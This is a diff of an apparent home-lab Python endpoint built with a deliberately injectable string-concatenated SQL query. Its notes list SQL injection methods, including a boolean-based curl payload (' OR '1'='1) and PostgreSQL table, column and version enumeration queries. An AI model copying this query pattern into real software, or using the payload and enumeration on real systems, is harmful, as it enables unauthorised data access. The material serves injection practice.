@@ -81,11 +81,11 @@ def list_documents():
     query = "SELECT * from documents where tenant_id = " + "'" + tenant_id + "';" # Only boolean based sql injection works with one - for authentication bypass 
     # query = "select * from documents where tenant_id = '%s'" % tenant_id
     # query = "select * from documents where tenant_id = '{}'".format(tenant_id)
-    # query = f"SELECT * from documents where tenant_id = '{tenant_id}'"
-    print(query)
-
-    db = psycopg.connect("postgresql://lab:change-me-pg@postgres:5432/docs")
-    rows = db.execute(query).fetchall()
+    # query = f"SELECT * from documents where tenant_id = '{tenant_id}'"#
+    
+    cursor = get_db()
+    #db = psycopg.connect("postgresql://lab:change-me-pg@postgres:5432/docs")
+    rows = cursor.execute(query).fetchall()
     return (rows)
 
 '''
@@ -93,6 +93,10 @@ Trying a few manual methods for sql injection prior to turning to sqlmap.
     - Executing multiple commands in a single query
     - Union based sql injection (extracting data from other tables)
     - Boolean based sql injection: 'curl -G --data-urlencode "tenant_id=' OR '1'='1" http://compute.home.lab:5000/documents | jq'
+    - For Database enumeration the user space tables would need to be enumerated:
+        1. leveraging pg_tables (PostgreSQL specific) you can see standard user creatd tables: SELECT tablename FROM pg_tables WHERE schemaname = 'public';
+        2. Leveraging information_schema to see what columns exist in a table and their data type: select column_name, data_type FROM information_schema.columns where table_name = 'documents';
+        3. Identify software version of database: select version();
 '''
 # --- your code starts here ----------------------------------------------------
 #
